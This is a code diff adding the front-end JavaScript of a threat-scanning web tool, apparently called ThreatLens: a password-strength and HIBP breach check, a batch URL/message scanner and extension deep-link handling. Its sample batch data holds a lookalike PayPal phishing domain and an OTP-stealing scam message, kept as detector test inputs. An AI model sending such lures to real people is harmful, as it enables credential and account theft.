+    document.getElementById('simCleanApkBtn').addEventListener('click', () => {
+      const content = new TextEncoder().encode('PK\x03\x04AndroidManifest.xml android.permission.INTERNET classes.dex');
+      handleFileSelect(new File([content], 'SimpleNotes_v1.apk', { type: 'application/vnd.android.package-archive' }), 'APK');
+    });
+
+    // =========================================================
+    // MODULE 8: PASSWORD CHECK (OFFLINE + HIBP k-ANONYMITY)
+    // =========================================================
+    document.getElementById('togglePwdVisBtn').addEventListener('click', () => {
+      const inp = document.getElementById('passwordInput');
+      const btn = document.getElementById('togglePwdVisBtn');
+      const show = inp.type === 'password';
+      inp.type = show ? 'text' : 'password';
+      btn.textContent = show ? 'Hide' : 'Show';
+    });
+
+    document.getElementById('sampleWeakPwdBtn').addEventListener('click', () => {
+      document.getElementById('passwordInput').value = 'Password123!';
+      document.getElementById('scanPasswordBtn').click();
+    });
+    document.getElementById('sampleStrongPwdBtn').addEventListener('click', () => {
+      document.getElementById('passwordInput').value = 'V9#kQ2!mZp8@Lx4$wR7^tB';
+      document.getElementById('scanPasswordBtn').click();
+    });
+
+    document.getElementById('scanPasswordBtn').addEventListener('click', async () => {
+      const pwd = document.getElementById('passwordInput').value;
+      if (!pwd) {
+        renderVerdict({
+          type: 'Password',
+          targetLabel: 'Empty Input',
+          score: 0,
+          findings: [{ severity: 'low', title: 'No Password Entered', detail: 'Enter a password to evaluate entropy and breach exposure.' }],
+          techDetails: [],
+          advice: 'Type a password or test one of the samples.',
+          engineLabel: 'Password Engine',
+          recordHistory: false
+        });
+        return;
+      }
+
+      setLoading(true, 'Computing password entropy & checking breach prefix...');
+      let pool = 0;
+      if (/[a-z]/.test(pwd)) pool += 26;
+      if (/[A-Z]/.test(pwd)) pool += 26;
+      if (/[0-9]/.test(pwd)) pool += 10;
+      if (/[^a-zA-Z0-9]/.test(pwd)) pool += 32;
+      const entropyBits = Math.round(pwd.length * Math.log2(Math.max(pool, 1)));
+
+      let risk = 0;
+      const findings = [];
+
+      if (pwd.length < 8) {
+        risk += 45;
+        findings.push({ severity: 'high', title: 'Too Short (< 8 characters)', detail: 'Short passwords can be brute-forced in seconds.' });
+      } else if (pwd.length < 12) {
+        risk += 20;
+        findings.push({ severity: 'medium', title: 'Moderate Length (< 12 characters)', detail: 'Aim for at least 12–16 characters for strong resistance.' });
+      }
+
+      if (pool <= 36) {
+        risk += 25;
+        findings.push({ severity: 'medium', title: 'Limited Character Diversity', detail: 'Mix uppercase, lowercase, numbers, and special symbols.' });
+      }
+      if (/^(1234|password|qwerty|admin|letmein|welcome)/i.test(pwd) || /(.)\1{2,}/.test(pwd)) {
+        risk += 30;
+        findings.push({ severity: 'high', title: 'Common Pattern / Repeated Characters', detail: 'Predictable dictionary words or repeated runs are cracked first.' });
+      }
+
+      let hibpStatus = 'Skipped (Offline Only)';
+      if (document.getElementById('hibpCheckToggle').checked) {
+        try {
+          const sha1 = (await digestHex('SHA-1', new TextEncoder().encode(pwd))).toUpperCase();
+          const prefix = sha1.slice(0, 5);
+          const suffix = sha1.slice(5);
+          const resp = await fetch(`https://api.pwnedpasswords.com/range/${prefix}`);
+          if (resp.ok) {
+            const text = await resp.text();
+            const matchLine = text.split('\n').find(l => l.startsWith(suffix));
+            if (matchLine) {
+              const count = parseInt(matchLine.split(':')[1] || '1', 10);
+              hibpStatus = `BREACHED (${count.toLocaleString()} exposures)`;
+              risk = Math.max(risk + 60, 85);
+              findings.unshift({
+                severity: 'high',
+                title: `Found in Data Breaches (${count.toLocaleString()} times)`,
+                detail: 'This exact password has appeared in public credential dumps. Never reuse it.'
+              });
+            } else {
+              hibpStatus = 'Not found in HIBP breach corpus';
+              findings.push({ severity: 'low', title: 'No Public Breach Match', detail: 'k-Anonymity SHA-1 prefix check found 0 matches in HIBP.' });
+            }
+          } else {
+            hibpStatus = 'HIBP lookup unavailable';
+          }
+        } catch (_) {
+          hibpStatus = 'Offline / Network blocked';
+        }
+      }
+
+      if (!findings.length) {
+        findings.push({ severity: 'low', title: 'Strong Password Entropy', detail: `${entropyBits} bits of entropy with solid length and character diversity.` });
+      }
+
+      renderVerdict({
+        type: 'Password',
+        targetLabel: `Password (${pwd.length} chars)`,
+        score: risk,
+        findings,
+        techDetails: [
+          { label: 'Length', value: `${pwd.length} characters` },
+          { label: 'Estimated Entropy', value: `${entropyBits} bits` },
+          { label: 'Character Pool Size', value: `${pool} symbols` },
+          { label: 'HIBP k-Anonymity', value: hibpStatus }
+        ],
+        advice: risk >= 55
+          ? 'UNSAFE PASSWORD: Change this immediately and use a unique 14+ character passphrase in a password manager.'
+          : risk >= 25
+          ? 'MODERATE PASSWORD: Increase length and avoid common patterns.'
+          : 'Strong password! Keep it unique per account and enable 2FA.',
+        engineLabel: 'Crypto SHA-1 + Entropy'
+      });
+    });
+
+    // =========================================================
+    // MODULE 9: BATCH SCANNER
+    // =========================================================
+    document.getElementById('sampleBatchBtn').addEventListener('click', () => {
+      document.getElementById('batchTextInput').value =
+        'https://www.github.com/security\n' +
+        'http://paypa1-login.xyz/verify\n' +
+        'URGENT: Your KYC expired! Send OTP immediately at http://192.168.1.50/kyc\n' +
+        'Hi team, the weekly standup notes are uploaded.';
+    });
+
+    function renderBatchSummary(results) {
+      const box = document.getElementById('batchResultsBox');
+      const list = document.getElementById('batchResultsList');
+      document.getElementById('batchCountLabel').textContent = `${results.length} item${results.length === 1 ? '' : 's'}`;
+      box.classList.remove('hidden');
+
+      list.innerHTML = results.map(r => {
+        const lvl = r.score >= 55 ? 'unsafe' : r.score >= 25 ? 'caution' : 'safe';
+        const cls = lvl === 'unsafe'
+          ? 'bg-rose-500/20 text-rose-300 border-rose-500/40'
+          : lvl === 'caution'
+          ? 'bg-amber-500/20 text-amber-300 border-amber-500/40'
+          : 'bg-emerald-500/20 text-emerald-300 border-emerald-500/40';
+        return `
+          <div class="px-3.5 py-2.5 flex items-center justify-between gap-3 text-xs">
+            <div class="min-w-0">
+              <p class="text-slate-200 font-medium truncate">${escapeHtml(r.targetLabel)}</p>
+              <p class="text-slate-500 truncate">${escapeHtml(r.findings[0]?.title || '')}</p>
+            </div>
+            <span class="px-2 py-0.5 rounded-full font-bold uppercase border shrink-0 ${cls}">${lvl} (${Math.min(100, Math.round(r.score))}%)</span>
+          </div>
+        `;
+      }).join('');
+
+      const maxScore = Math.max(...results.map(r => r.score), 0);
+      const unsafeCount = results.filter(r => r.score >= 55).length;
+      const cautionCount = results.filter(r => r.score >= 25 && r.score < 55).length;
+      const safeCount = results.length - unsafeCount - cautionCount;
+
+      renderVerdict({
+        type: 'Batch',
+        targetLabel: `${results.length} Items (${unsafeCount} unsafe)`,
+        score: maxScore,
+        findings: results.slice(0, 8).map(r => ({
+          severity: r.score >= 55 ? 'high' : r.score >= 25 ? 'medium' : 'low',
+          title: `${r.targetLabel.slice(0, 48)} — ${r.score >= 55 ? 'UNSAFE' : r.score >= 25 ? 'SUSPICIOUS' : 'SAFE'} (${Math.min(100, Math.round(r.score))}%)`,
+          detail: r.findings[0]?.title || 'Scanned'
+        })),
+        techDetails: [
+          { label: 'Total Scanned', value: String(results.length) },
+          { label: 'Safe / Suspicious / Unsafe', value: `${safeCount} / ${cautionCount} / ${unsafeCount}` }
+        ],
+        advice: unsafeCount > 0
+          ? `${unsafeCount} high-risk item(s) detected in batch. Review flagged rows before opening.`
+          : 'Batch scan completed with no high-risk threats.',
+        engineLabel: results[0]?.engineLabel || 'Batch Engine'
+      });
+    }
+
+    document.getElementById('runBatchTextBtn').addEventListener('click', async () => {
+      const lines = document.getElementById('batchTextInput').value
+        .split(/\r?\n/)
+        .map(l => l.trim())
+        .filter(Boolean);
+      if (!lines.length) {
+        renderVerdict({
+          type: 'Batch',
+          targetLabel: 'Empty Batch',
+          score: 0,
+          findings: [{ severity: 'low', title: 'No Lines Provided', detail: 'Enter one URL or message per line to run a batch scan.' }],
+          techDetails: [],
+          advice: 'Paste URLs/messages or click Load Sample Batch.',
+          engineLabel: 'Validation',
+          recordHistory: false
+        });
+        return;
+      }
+
+      setLoading(true, `Running batch scan across ${lines.length} item(s)...`);
+      const results = [];
+      for (const line of lines.slice(0, 25)) {
+        const isUrlOnly = /^(https?:\/\/|www\.)\S+$/i.test(line);
+        try {
+          const data = isUrlOnly
+            ? await callBackendJson('/api/scan-url', { url: line }, 8000)
+            : await callBackendJson('/api/scan-message', { sender: '', subject: '', body: line }, 8000);
+          results.push(mapBackendToVerdict('Batch', data));
+        } catch (_) {
+          results.push(isUrlOnly ? analyzeUrlLocal(line) : analyzeMessageLocal('', '', line));
+        }
+      }
+      renderBatchSummary(results);
+    });
+
+    document.getElementById('batchFilesInput').addEventListener('change', async e => {
+      const files = Array.from(e.target.files || []);
+      if (!files.length) return;
+      setLoading(true, `Scanning ${files.length} uploaded file(s)...`);
+      const results = [];
+      for (const f of files.slice(0, 15)) {
+        const isImg = /\.(png|jpe?g|gif|webp|bmp|svg)$/i.test(f.name);
+        try {
+          const data = await callBackendFile(isImg ? '/api/scan-image' : '/api/scan-file', f, 15000);
+          results.push(mapBackendToVerdict('Batch File', data));
+        } catch (_) {
+          results.push(isImg ? await analyzeImageLocal(f) : await analyzeFileLocal(f));
+        }
+      }
+      renderBatchSummary(results);
+    });
+
+    // Initialize icons, check FastAPI status, and handle deep-link query params from ThreatLens Live Guard
+    function activateTab(target) {
+      const btn = document.querySelector(`.tab-btn[data-tab="${target}"]`);
+      if (btn) btn.click();
+    }
+
+    async function handleExtensionDeepLink() {
+      const params = new URLSearchParams(window.location.search);
+      const tab = params.get('tab');
+      const target = params.get('target') || '';
+      const sender = params.get('sender') || '';
+      const subject = params.get('subject') || '';
+      const body = params.get('body') || '';
+      if (!tab) return;
+      activateTab(tab);
+      if (tab === 'url' && target) {
+        document.getElementById('urlInput').value = target;
+        await runUrlScan(target);
+      } else if (tab === 'message' && (sender || subject || body || target)) {
+        document.getElementById('senderInput').value = sender;
+        document.getElementById('subjectInput').value = subject;
+        document.getElementById('messageInput').value = body || target;
+        await runMessageScan(sender, subject, body || target);
+      }
+    }
+
+    lucide.createIcons();
+    checkBackendHealth().then(handleExtensionDeepLink);
+  </script>
+</body>
+</html>
+
